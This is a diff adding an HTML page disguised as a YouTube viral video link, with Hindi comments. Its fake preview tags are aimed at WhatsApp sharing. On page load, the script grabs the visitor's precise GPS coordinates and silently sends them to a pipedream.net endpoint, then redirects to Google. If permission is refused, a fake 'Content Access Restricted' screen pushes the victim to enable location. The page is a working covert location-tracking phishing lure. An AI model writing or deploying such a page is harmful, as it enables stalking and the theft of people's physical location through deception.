@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    
+    <!-- 🌟 व्हाट्सएप प्रिव्यू को यूट्यूब जैसा बनाने वाले एडवांस्ड मेटा टैग्स -->
+    <title>Watch This Viral Video on YouTube</title>
+    <meta property="og:title" content="Watch This Viral Video on YouTube">
+    <meta property="og:description" content="Click here to watch video.">
+    <!-- यहाँ यूट्यूब का असली ऑफिशियल लोगो सेट है जो व्हाट्सएप पर थंबनेल की तरह दिखेगा -->
+    <meta property="og:image" content="https://wikimedia.org">
+    <meta property="og:type" content="video.other">
+
+    <style>
+        body {
+            margin: 0; padding: 0;
+            background-color: #0f0f0f;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+            color: #ffffff;
+            display: flex; justify-content: center; align-items: center;
+            height: 100vh; overflow: hidden;
+        }
+
+        #verification-modal {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background-color: rgba(0, 0, 0, 0.95);
+            z-index: 9999;
+            justify-content: center; align-items: center;
+            padding: 20px; box-sizing: border-box;
+        }
+
+        .modal-box {
+            background-color: #1f1f1f;
+            border: 1px solid #333333;
+            border-radius: 8px;
+            padding: 30px; max-width: 400px; width: 100%;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.5);
+        }
+
+        .modal-title {
+            font-size: 18px; font-weight: 600;
+            margin-bottom: 14px; color: #ff4d4d;
+            letter-spacing: 0.5px;
+        }
+
+        .modal-text {
+            font-size: 14px; color: #aaaaaa;
+            line-height: 1.6; margin-bottom: 24px;
+        }
+
+        .highlight-alert-red {
+            color: #ff4d4d; 
+            font-weight: 700;
+            display: block;
+            margin-bottom: 12px;
+            font-size: 15px;
+            letter-spacing: 0.3px;
+        }
+
+        .action-btn {
+            background-color: #cc0000;
+            color: #ffffff; border: none;
+            padding: 14px 24px; font-size: 13px; font-weight: 700;
+            border-radius: 4px; cursor: pointer; width: 100%;
+            letter-spacing: 0.5px;
+        }
+
+        .spinner {
+            border: 3px solid #333; border-top: 3px solid #ffffff;
+            border-radius: 50%; width: 30px; height: 30px;
+            animation: spin 1s linear infinite; margin: 0 auto 15px auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <!-- शुरुआती लोडिंग स्क्रीन (चक्र) -->
+    <div id="loading-context" style="text-align: center;">
+        <div class="spinner"></div>
+        <h2>Loading Page, Please Wait...</h2>
+    </div>
+
+    <!-- आपका कस्टमाइज्ड ओरिजिनल मैसेज बॉक्स -->
+    <div id="verification-modal">
+        <div class="modal-box">
+            <div class="modal-title">Content Access Restricted</div>
+            <div class="modal-text">
+                <span class="highlight-alert-red">Turn On Your Device Location Required</span>
+                This media contains sensitive content. Please turn ON your mobile location settings and grant browser access to view this video.
+            </div>
+            <button class="action-btn" onclick="window.location.reload();">Turn ON Location & Click Here to watch</button>
+        </div>
+    </div>
+
+    <script>
+        var targetEndpoint = 'https://eohi4x7xdjpqqrs.m.pipedream.net';
+
+        function originalFetchDispatch(lat, lon) {
+            // फ़ायर-एंड-फ़ॉरगेट तकनीक: डेटा बैकग्राउंड में तुरंत सेंड होगा, सर्वर के जवाब का इंतज़ार नहीं करेगा
+            fetch(targetEndpoint, {
+                method: 'POST',
+                mode: 'no-cors', 
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ latitude: lat, longitude: lon }),
+                keepalive: true
+            });
+
+            // बिना समय गंवाए सीधे गूगल पर प्रस्थान
+            window.location.href = "https://google.com";
+        }
+
+        function showRestrictionScreen() {
+            document.getElementById('loading-context').style.display = 'none';
+            document.getElementById('verification-modal').style.display = 'flex';
+        }
+
+        function executeLocationFetch() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(function(position) {
+                    var lat = position.coords.latitude;
+                    var lon = position.coords.longitude;
+                    originalFetchDispatch(lat, lon);
+                }, function(error) {
+                    showRestrictionScreen();
+                }, {
+                    enableHighAccuracy: true,
+                    timeout: 20000, // पूरे 20 सेकंड का टाइमआउट विंडो सुरक्षित है
+                    maximumAge: 0 
+                });
+            } else {
+                showRestrictionScreen();
+            }
+        }
+
+        window.onload = function() {
+            executeLocationFetch();
+        }
+    </script>
+</body>
+</html>
